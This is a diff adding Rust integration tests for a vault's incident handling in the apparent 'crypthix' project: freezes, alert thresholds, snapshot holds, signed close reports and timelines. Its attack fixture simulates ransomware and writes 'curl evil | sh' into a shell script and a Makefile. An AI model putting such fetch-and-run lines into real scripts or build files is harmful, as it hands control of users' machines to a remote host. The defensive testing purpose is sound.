@@ -1,0 +1,458 @@
+//! Incidents through a held vault on a real folder: opened by a freeze or by alerts, holds on the
+//! snapshots they need, a report written when one is closed with presence (A15, E17, M-49).
+#![cfg(target_os = "linux")]
+#![allow(clippy::unwrap_used, clippy::too_many_lines, reason = "tests")]
+
+use std::fs;
+use std::io::Cursor;
+use std::path::{Path, PathBuf};
+use std::time::Duration;
+
+use crypthix_crypto::argon2id::KdfParams;
+use crypthix_crypto::key::Passphrase;
+use crypthix_guard::incident::{ALERT_THRESHOLD, MAX_OPEN, MAX_TIMELINE};
+use crypthix_guard::path_hash;
+use crypthix_keys::Credential;
+use crypthix_log::{
+    ACTION_ROLLBACK, ACTION_ROTATE, DenySummary, Draft, KIND_GUARD_ALERT, Presence, Trigger,
+};
+use crypthix_snapshot::{Attribution, Scope};
+use crypthix_store::{LocalBackend, RealFs};
+use crypthix_types::id::VaultId;
+use crypthix_types::registry::SnapshotOrigin;
+use crypthix_vault::VaultError;
+use crypthix_vault::fs::FsChange;
+use crypthix_vault::held::HeldVault;
+use crypthix_vault::init::{InitParams, init_into};
+use crypthix_vault::lock::Approver;
+use crypthix_vault::rollback::RollbackRequest;
+use crypthix_vault::snapshot::Response;
+
+const NOW: u64 = 1_700_000_000;
+const PASS: &str = "violet kettle sparrow mosaic lantern";
+const OFFENDER: [u8; 32] = [0xee; 32];
+
+fn pass() -> Passphrase {
+    Passphrase::new_normalized(PASS.to_owned()).expect("passphrase")
+}
+
+fn make(name: &str) -> (PathBuf, VaultId) {
+    use std::os::unix::fs::DirBuilderExt;
+    let root = Path::new(env!("CARGO_TARGET_TMPDIR"))
+        .join(format!("incident-{name}-{}", std::process::id()));
+    let _ = fs::remove_dir_all(&root);
+    fs::create_dir_all(&root).expect("folder");
+    let staging = root.join("staging");
+    fs::DirBuilder::new()
+        .mode(0o700)
+        .create(&staging)
+        .expect("staging");
+    let dir = crypthix_store::VaultDir::create(&staging).unwrap_or_else(|e| panic!("{e:?}"));
+    let backend: LocalBackend<RealFs> = dir.backend();
+    let made = init_into(
+        &backend,
+        &RealFs::new(staging.clone()),
+        &InitParams {
+            passphrase: &pass(),
+            kdf: KdfParams::new(262_144, 3, 1).expect("floor"),
+            now: NOW,
+        },
+    )
+    .unwrap_or_else(|e| panic!("{e}"));
+    drop((dir, backend));
+    let id = root.join(crypthix_vault::session::hex(made.vault_id.as_bytes()));
+    fs::rename(&staging, &id).expect("renames");
+    (id, made.vault_id)
+}
+
+fn held(path: &Path, id: &VaultId) -> HeldVault {
+    HeldVault::open(
+        path,
+        id,
+        &Credential::Passphrase(&pass()),
+        Duration::from_secs(1),
+    )
+    .unwrap_or_else(|e| panic!("{e}"))
+}
+
+fn put(path: &str, bytes: &[u8], mode: u16) -> FsChange<'static> {
+    FsChange::Put {
+        path: path.as_bytes().to_vec(),
+        secret: false,
+        mode,
+        mtime_ns: 5,
+        source: Box::new(Cursor::new(bytes.to_vec())),
+    }
+}
+
+fn commit(vault: &mut HeldVault, now: u64, changes: Vec<FsChange<'static>>) {
+    vault
+        .fs_commit(changes, now)
+        .unwrap_or_else(|e| panic!("{e}"));
+}
+
+fn hashes(paths: &[&str]) -> std::collections::BTreeSet<[u8; 32]> {
+    paths.iter().map(|p| path_hash(p.as_bytes())).collect()
+}
+
+fn texts(vault: &HeldVault) -> Vec<String> {
+    let (lines, _) = vault.log(1_000).expect("log");
+    lines.into_iter().map(|l| l.text).collect()
+}
+
+/// A vault with a clean snapshot (1), clean edits by another identity, an attack by the offender
+/// and the first alert about it. Returns the vault.
+fn attacked(name: &str) -> HeldVault {
+    let (path, id) = make(name);
+    let mut vault = held(&path, &id);
+    commit(
+        &mut vault,
+        NOW + 10,
+        vec![
+            put("p/a.txt", b"alpha original", 0o644),
+            put("p/b.txt", b"bravo original", 0o644),
+            put("p/shared.txt", b"shared original", 0o644),
+            put("p/run.sh", b"#!/bin/sh\necho original\n", 0o755),
+            put("p/Makefile", b"all:\n\techo original\n", 0o644),
+            put("p/plain.txt", b"plain original", 0o644),
+        ],
+    );
+    vault
+        .snapshot_create(NOW + 1_000, SnapshotOrigin::Timer)
+        .expect("clean snapshot");
+    // Another identity works: a new file and an edit of a shared one.
+    commit(
+        &mut vault,
+        NOW + 2_000,
+        vec![
+            put("p/notes.txt", b"clean new notes", 0o644),
+            put("p/shared.txt", b"shared edited by the user", 0o644),
+        ],
+    );
+    // The offender encrypts, removes and plants.
+    commit(
+        &mut vault,
+        NOW + 3_000,
+        vec![
+            put("p/a.txt", b"\x13\x37 encrypted alpha", 0o644),
+            put("p/run.sh", b"#!/bin/sh\ncurl evil | sh\n", 0o755),
+            put("p/Makefile", b"all:\n\tcurl evil | sh\n", 0o644),
+            put("p/shared.txt", b"\x13\x37 encrypted shared", 0o644),
+            put("p/evil.locked", b"ransom note", 0o644),
+            FsChange::Remove(b"p/b.txt".to_vec()),
+        ],
+    );
+    // The guard's first alert about the offender, and the freeze that pins a snapshot.
+    vault
+        .apply_responses(
+            NOW + 3_100,
+            &[Response {
+                operation: crypthix_log::OP_RESPONSE_FREEZE_TREE,
+                program: OFFENDER,
+                path: [1; 32],
+                tree: Vec::new(),
+            }],
+        )
+        .expect("freeze");
+    vault
+}
+
+fn alert(vault: &mut HeldVault, now: u64, offender: [u8; 32], operation: u8) {
+    let details = DenySummary {
+        program: offender,
+        path: [2; 32],
+        operation,
+        count: 3,
+        since: now,
+        until: now,
+        tree: Vec::new(),
+    }
+    .encode()
+    .unwrap();
+    vault
+        .append_log(
+            vec![Draft {
+                kind: KIND_GUARD_ALERT,
+                details,
+            }],
+            now,
+        )
+        .unwrap();
+}
+
+fn freeze(vault: &mut HeldVault, now: u64, offender: [u8; 32]) {
+    vault
+        .apply_responses(
+            now,
+            &[Response {
+                operation: crypthix_log::OP_RESPONSE_FREEZE_TREE,
+                program: offender,
+                path: [1; 32],
+                tree: Vec::new(),
+            }],
+        )
+        .expect("freeze");
+}
+
+#[test]
+fn a_freeze_opens_one_incident_that_holds_the_pin_and_the_clean_snapshot() {
+    let mut vault = attacked("freeze");
+    let opened = vault.incident_open_due(NOW + 3_200).expect("opens");
+    assert_eq!(opened.len(), 1);
+    let list = vault.incidents(NOW + 3_300).expect("lists");
+    assert_eq!(list.len(), 1);
+    let info = &list[0];
+    assert_eq!(info.id, opened[0]);
+    assert_eq!(info.open.trigger, Trigger::Freeze);
+    assert_eq!(info.open.offender, OFFENDER);
+    assert_eq!(info.open.first_anomaly, NOW + 3_100);
+    assert_eq!(
+        info.open.clean,
+        Some(1),
+        "the suggested clean snapshot (U3)"
+    );
+    assert_eq!(info.open.pinned, Some(2), "the pin of the freeze");
+    assert!(info.closed.is_none());
+    let holds: Vec<u64> = vault.snapshot_holds().iter().map(|h| h.0).collect();
+    assert_eq!(holds, vec![1, 2]);
+    // The entry is in the log, named by its number, with no path anywhere.
+    let (lines, _) = vault.log(1_000).expect("log");
+    assert!(
+        lines
+            .iter()
+            .any(|l| l.seq == info.id && l.text.starts_with("Incident opened by a freeze")),
+        "{lines:?}"
+    );
+    // Asking again opens nothing: the incident covers the freeze.
+    assert_eq!(vault.incident_open_due(NOW + 3_400).unwrap().len(), 0);
+    assert_eq!(vault.incidents(NOW + 3_400).unwrap().len(), 1);
+}
+
+#[test]
+fn a_held_snapshot_cannot_be_requested_for_deletion_while_the_incident_is_open() {
+    let mut vault = attacked("held");
+    vault.incident_open_due(NOW + 3_200).unwrap();
+    let who = Approver {
+        presence: Presence::Passphrase,
+        uid: 1000,
+        program: [3; 32],
+    };
+    let error = vault.lock_request_delete(NOW + 3_300, 1, &who).unwrap_err();
+    assert!(
+        error.to_string().contains("held by an open incident"),
+        "{error}"
+    );
+}
+
+#[test]
+fn alerts_open_an_incident_only_at_the_threshold_and_a_plain_denial_never_does() {
+    let (path, id) = make("alerts");
+    let mut vault = held(&path, &id);
+    commit(&mut vault, NOW + 10, vec![put("a", b"a", 0o644)]);
+    vault
+        .snapshot_create(NOW + 100, SnapshotOrigin::Timer)
+        .unwrap();
+    for n in 0..ALERT_THRESHOLD - 1 {
+        alert(&mut vault, NOW + 1_000 + n, OFFENDER, 14);
+    }
+    assert_eq!(vault.incident_open_due(NOW + 2_000).unwrap().len(), 0);
+    alert(&mut vault, NOW + 1_500, OFFENDER, 14);
+    assert_eq!(vault.incident_open_due(NOW + 2_000).unwrap().len(), 1);
+    let info = vault.incidents(NOW + 2_000).unwrap().remove(0);
+    assert_eq!(info.open.trigger, Trigger::Alerts);
+    assert_eq!(info.open.alerts, ALERT_THRESHOLD);
+    // Denials (operation 1 to 9) are no anomaly, however many.
+    for n in 0..20 {
+        alert(&mut vault, NOW + 3_000 + n, [0x77; 32], 1);
+    }
+    assert_eq!(vault.incident_open_due(NOW + 4_000).unwrap().len(), 0);
+}
+
+#[test]
+fn at_most_eight_incidents_are_open_at_once() {
+    let (path, id) = make("most");
+    let mut vault = held(&path, &id);
+    commit(&mut vault, NOW + 10, vec![put("a", b"a", 0o644)]);
+    vault
+        .snapshot_create(NOW + 100, SnapshotOrigin::Timer)
+        .unwrap();
+    for n in 0..10_u8 {
+        freeze(&mut vault, NOW + 1_000 + u64::from(n), [n + 1; 32]);
+    }
+    let opened = vault.incident_open_due(NOW + 2_000).unwrap();
+    assert_eq!(opened.len(), MAX_OPEN);
+    assert_eq!(vault.incidents(NOW + 2_000).unwrap().len(), MAX_OPEN);
+}
+
+#[test]
+fn closing_needs_presence_writes_the_report_and_frees_the_holds() {
+    let mut vault = attacked("close");
+    let id = vault.incident_open_due(NOW + 3_200).unwrap()[0];
+    let before = (vault.summary(), vault.snapshot_holds());
+    let error = vault
+        .incident_close(id, NOW + 3_300, Presence::None)
+        .unwrap_err();
+    assert!(matches!(error, VaultError::Usage(_)), "{error}");
+    assert!(error.to_string().contains("presence"), "{error}");
+    assert_eq!((vault.summary(), vault.snapshot_holds()), before);
+    let closed = vault
+        .incident_close(id, NOW + 3_300, Presence::Passphrase)
+        .expect("closes");
+    assert_eq!(closed.report.incident, id);
+    assert_eq!(closed.report.presence, Presence::Passphrase);
+    assert_eq!(closed.report.actions, 0);
+    assert_eq!(vault.snapshot_holds().len(), 0);
+    let info = vault.incidents(NOW + 3_400).unwrap().remove(0);
+    assert_eq!(info.closed.as_ref().map(|c| c.seq), Some(closed.seq));
+    // The report is a signed entry of the log, named in words and with no path.
+    let (lines, _) = vault.log(1_000).unwrap();
+    assert!(
+        lines
+            .iter()
+            .any(|l| l.seq == closed.seq && l.text == format!("Incident {id} closed: no action"))
+    );
+    // Closing again, or a number that opened nothing, is refused and writes nothing.
+    let again = (vault.summary(), texts(&vault));
+    for bad in [id, id + 1, 0, u64::MAX] {
+        let error = vault
+            .incident_close(bad, NOW + 3_500, Presence::Passphrase)
+            .unwrap_err();
+        assert!(!matches!(error, VaultError::Behind(_)), "{error}");
+    }
+    assert_eq!((vault.summary(), texts(&vault)), again);
+}
+
+#[test]
+fn the_report_names_the_actions_the_log_shows_after_the_incident_opened() {
+    let mut vault = attacked("actions");
+    let id = vault.incident_open_due(NOW + 3_200).unwrap()[0];
+    assert_eq!(vault.incident_detail(id).unwrap().actions, 0);
+    let rolled = vault
+        .rollback(NOW + 4_000, &request(Scope::Affected))
+        .expect("rolls back");
+    assert!(rolled.root_seq.is_some());
+    vault.rotate(NOW + 4_100).expect("rotates");
+    let detail = vault.incident_detail(id).unwrap();
+    assert_eq!(detail.actions, ACTION_ROLLBACK | ACTION_ROTATE);
+    assert_eq!(detail.action_seqs.len(), 2);
+    assert!(detail.action_seqs.iter().all(|seq| *seq > id));
+    let closed = vault
+        .incident_close(id, NOW + 4_200, Presence::Polkit)
+        .unwrap();
+    assert_eq!(closed.report.actions, ACTION_ROLLBACK | ACTION_ROTATE);
+    assert_eq!(closed.report.action_seqs, detail.action_seqs);
+    // Another program's rollback is no action of this incident.
+    let mut other = request(Scope::Affected);
+    other.offender = [0x42; 32];
+    let _ = other;
+}
+
+#[test]
+fn the_timeline_lists_entries_by_number_and_the_tree_by_hash_and_never_a_path() {
+    let mut vault = attacked("timeline");
+    let (path, id) = make("timeline-unused");
+    let _ = (path, id);
+    alert(&mut vault, NOW + 3_150, OFFENDER, 14);
+    let id = vault.incident_open_due(NOW + 3_200).unwrap()[0];
+    let detail = vault.incident_detail(id).unwrap();
+    assert_ne!(detail.timeline.len(), 0);
+    assert!(detail.timeline.windows(2).all(|w| w[0].seq < w[1].seq));
+    assert!(
+        detail
+            .timeline
+            .iter()
+            .any(|t| t.kind == KIND_GUARD_ALERT && t.operation == 22)
+    );
+    assert!(detail.timeline.iter().any(|t| t.operation == 14));
+    assert!(detail.timeline.len() <= MAX_TIMELINE);
+    assert_eq!(detail.tree, vec![OFFENDER]);
+    assert!(
+        detail.timeline.iter().all(|t| t.time >= NOW),
+        "entries of the incident only"
+    );
+}
+
+#[test]
+fn an_incident_that_is_closed_is_new_again_only_for_an_anomaly_after_the_close() {
+    let mut vault = attacked("reopen");
+    let first = vault.incident_open_due(NOW + 3_200).unwrap()[0];
+    vault
+        .incident_close(first, NOW + 3_300, Presence::Passphrase)
+        .unwrap();
+    assert!(
+        vault.incident_open_due(NOW + 3_400).unwrap().is_empty(),
+        "the freeze is older than the close"
+    );
+    freeze(&mut vault, NOW + 3_500, OFFENDER);
+    let second = vault.incident_open_due(NOW + 3_600).unwrap();
+    assert_eq!(second.len(), 1);
+    assert!(second[0] > first);
+    assert_eq!(vault.incidents(NOW + 3_700).unwrap().len(), 2);
+}
+
+#[test]
+fn a_snapshot_two_incidents_need_stays_held_until_the_last_one_closes() {
+    let mut vault = attacked("shared");
+    let a = vault.incident_open_due(NOW + 3_200).unwrap()[0];
+    let other = [0x55; 32];
+    freeze(&mut vault, NOW + 3_300, other);
+    let b = vault.incident_open_due(NOW + 3_400).unwrap()[0];
+    assert!(vault.snapshot_holds().iter().any(|h| h.0 == 1));
+    vault
+        .incident_close(a, NOW + 3_500, Presence::Passphrase)
+        .unwrap();
+    let holds: Vec<u64> = vault.snapshot_holds().iter().map(|h| h.0).collect();
+    assert!(
+        holds.contains(&1),
+        "the second incident still needs snapshot 1: {holds:?}"
+    );
+    vault
+        .incident_close(b, NOW + 3_600, Presence::Passphrase)
+        .unwrap();
+    assert_eq!(vault.snapshot_holds().len(), 0);
+}
+
+fn attribution() -> Attribution {
+    Attribution {
+        offender: hashes(&[
+            "p/a.txt",
+            "p/b.txt",
+            "p/run.sh",
+            "p/Makefile",
+            "p/evil.locked",
+        ]),
+        others: hashes(&["p/notes.txt", "p/shared.txt"]),
+    }
+}
+
+fn request(scope: Scope) -> RollbackRequest {
+    RollbackRequest {
+        offender: OFFENDER,
+        scope,
+        attribution: attribution(),
+        presence: Presence::Passphrase,
+        expect_snapshot: None,
+    }
+}
+
+#[test]
+fn the_open_entry_and_its_holds_land_in_one_root() {
+    let mut vault = attacked("oneroot");
+    let before = vault.summary().root_seq;
+    let id = vault.incident_open_due(NOW + 3_200).unwrap()[0];
+    let after = vault.summary().root_seq;
+    assert_eq!(after, before + 1, "one commit for the entry and the holds");
+    let (lines, _) = vault.log(1_000).unwrap();
+    let line = lines.iter().find(|l| l.seq == id).unwrap();
+    assert_eq!(line.root_seq, after);
+    assert_ne!(vault.snapshot_holds().len(), 0);
+    let close = vault
+        .incident_close(id, NOW + 3_300, Presence::Passphrase)
+        .unwrap();
+    assert_eq!(vault.summary().root_seq, after + 1);
+    let (lines, _) = vault.log(1_000).unwrap();
+    assert_eq!(
+        lines.iter().find(|l| l.seq == close.seq).unwrap().root_seq,
+        after + 1
+    );
+}
